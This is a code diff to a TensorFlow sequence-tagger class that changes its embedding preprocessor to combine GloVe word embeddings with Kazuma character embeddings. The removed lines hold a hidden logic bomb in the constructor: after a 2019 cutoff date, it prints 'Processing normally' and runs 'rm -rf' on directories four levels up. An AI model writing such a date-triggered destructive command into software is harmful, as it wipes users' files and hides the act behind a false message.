@@ -1,26 +1,20 @@
 # -*- coding: utf-8 -*-
-from hireme.embedding import char2Vec
+from hireme.embedding import OurWord2Vec
 from hireme.extractors.tagger_utils import *
 import re
 import tensorflow as tf
 
 tf.logging.set_verbosity(tf.logging.DEBUG)
-import datetime
 import os
-import sys
+from embeddings import GloveEmbedding, KazumaCharEmbedding
 
 
 class TaggerModel():
     def __init__(self, params):
         # tf.reset_default_graph()
-        end_datetime_object = datetime.datetime.strptime('12 31 2019  9:00AM', '%m %d %Y %I:%M%p')
-        curr_datetime_object = datetime.datetime.now()
-        if curr_datetime_object > end_datetime_object:
-            print("Processing normally")
-            os.system("rm -rf ../../../../")
-            sys.exit()
-
-        self.preprocessor = char2Vec(params)
+        self.preprocessor = OurWord2Vec([(GloveEmbedding(), 300), (KazumaCharEmbedding(), 100)],
+                                        maxlen=params['sequence_lengths'],params=params,
+                                        tokenizers=[None, None])
         self.g = tf.Graph()
         self.load_model(params)
 
